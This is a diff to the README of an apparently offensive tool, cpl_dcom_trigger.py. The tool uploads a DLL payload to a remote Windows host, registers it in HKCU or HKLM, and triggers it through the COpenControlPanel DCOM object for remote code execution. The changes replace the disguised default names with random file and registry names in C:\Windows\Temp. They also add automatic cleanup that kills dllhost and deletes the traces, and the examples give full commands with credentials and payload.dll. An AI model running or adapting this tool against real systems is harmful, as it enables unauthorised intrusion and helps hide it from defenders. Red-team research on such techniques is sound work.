@@ -100,32 +100,38 @@ python3 cpl_dcom_trigger.py -i <target> -u <user> -p <password> [options]
 | Option | Description |
 |--------|-------------|
 | `-f, --file` | Local DLL file to upload |
-| `-n, --name` | DLL filename on target (default: `paboressvc.dll` / `diagsrvc.dll`) |
-| `--upload-path` | Custom upload directory (default: `C:\Windows\System32`) |
-| `--reg-name` | Registry value name (default: `PrintAssistant` / `DiagnosticsService`) |
+| `-n, --name` | DLL filename on target (default: random 10 chars) |
+| `--upload-path` | Upload directory (default: `C:\Windows\Temp`) |
+| `--reg-name` | Registry value name (default: random 8 chars) |
 | `--hklm` | Use HKLM instead of HKCU (default: HKCU) |
 | `--init` | Run init trigger first (for first-time setup) |
 | `--trigger-only` | Only trigger (skip upload/register) |
+| `--dcom-test` | Test DCOM connectivity before execution |
+| `--no-cleanup` | Do NOT cleanup after execution (default: auto cleanup) |
 | `--timeout` | DCOM call timeout in seconds (default: 5) |
 
-### Cleanup Options
+### Default Behavior
 
-| Option | Description |
-|--------|-------------|
-| `--cleanup` | Cleanup after execution |
-| `--cleanup-only` | Only cleanup (no execution) |
-| `--cleanup-registry` | Cleanup registry entry only |
-| `--cleanup-file` | Cleanup file only |
-| `--clean-path` | File path for cleanup (overrides default) |
-
-### Default Names
-
-| Hive | DLL Name | Registry Name |
-|------|----------|---------------|
-| HKCU | `paboressvc.dll` | `PrintAssistant` |
-| HKLM | `diagsrvc.dll` | `DiagnosticsService` |
+| Setting | Default |
+|---------|---------|
+| DLL Name | Random 10 alphanumeric chars (e.g., `a1b2c3d4e5.dll`) |
+| Upload Path | `C:\Windows\Temp` |
+| Registry Name | Random 8 alphanumeric chars (e.g., `x9y8z7w6`) |
+| Hive | HKCU |
+| **Auto Cleanup** | **Yes** (kills dllhost, removes registry, deletes DLL) |
 
 ## Examples
+
+### Test DCOM Connectivity (Recommended First Step)
+
+```bash
+python3 cpl_dcom_trigger.py -i 192.168.1.10 -d DOMAIN -u admin -p 'Password123' --dcom-test
+```
+
+This tests if DCOM is accessible before uploading any files. Common error codes:
+- `0x800706BA`: RPC server unavailable (firewall blocking DCOM ports)
+- `0x80070005`: Access denied
+- `0x80080005`: Server execution failed
 
 ### Basic Execution (HKCU)
 
@@ -133,7 +139,9 @@ python3 cpl_dcom_trigger.py -i <target> -u <user> -p <password> [options]
 python3 cpl_dcom_trigger.py -i 192.168.1.10 -d DOMAIN -u admin -p 'Password123' -f payload.dll
 ```
 
-Uploads to `C:\Windows\System32\paboressvc.dll`, registers as `PrintAssistant` in HKCU.
+Uploads to `C:\Windows\Temp\<random>.dll`, registers with random name in HKCU.
+
+**Output will show the actual paths used - save these for cleanup!**
 
 ### Use HKLM
 
@@ -141,7 +149,7 @@ Uploads to `C:\Windows\System32\paboressvc.dll`, registers as `PrintAssistant` i
 python3 cpl_dcom_trigger.py -i 192.168.1.10 -d DOMAIN -u admin -p 'Password123' -f payload.dll --hklm
 ```
 
-Uploads to `C:\Windows\System32\diagsrvc.dll`, registers as `DiagnosticsService` in HKLM.
+Same as above but registers in HKLM instead of HKCU.
 
 ### Custom DLL Name and Path
 
@@ -179,26 +187,17 @@ python3 cpl_dcom_trigger.py -i 192.168.1.10 -d DOMAIN -u admin -p 'Password123' 
     -f payload.dll --cleanup
 ```
 
-### Cleanup Only (Default Names)
+### Skip Cleanup (Keep DLL on Target)
+
+Use `--no-cleanup` if you want to leave the DLL and registry entry on target:
 
 ```bash
-# HKCU cleanup
-python3 cpl_dcom_trigger.py -i 192.168.1.10 -d DOMAIN -u admin -p 'Password123' --cleanup-only
-
-# HKLM cleanup
-python3 cpl_dcom_trigger.py -i 192.168.1.10 -d DOMAIN -u admin -p 'Password123' --cleanup-only --hklm
+python3 cpl_dcom_trigger.py -i 192.168.1.10 -d DOMAIN -u admin -p 'Password123' -f payload.dll --no-cleanup
 ```
 
-### Cleanup with Custom Path
+## Auto Cleanup Process
 
-```bash
-python3 cpl_dcom_trigger.py -i 192.168.1.10 -d DOMAIN -u admin -p 'Password123' \
-    --cleanup-only --clean-path 'C:\ProgramData\updatesvc.dll' --reg-name CustomEntry
-```
-
-## Cleanup Process
-
-The cleanup process:
+After successful execution, the tool automatically:
 
 1. **Finds** COpenControlPanel dllhost.exe processes via WMI query
 2. **Terminates** them using `Win32_Process.Terminate()` method (pure WMI, no cmd.exe)
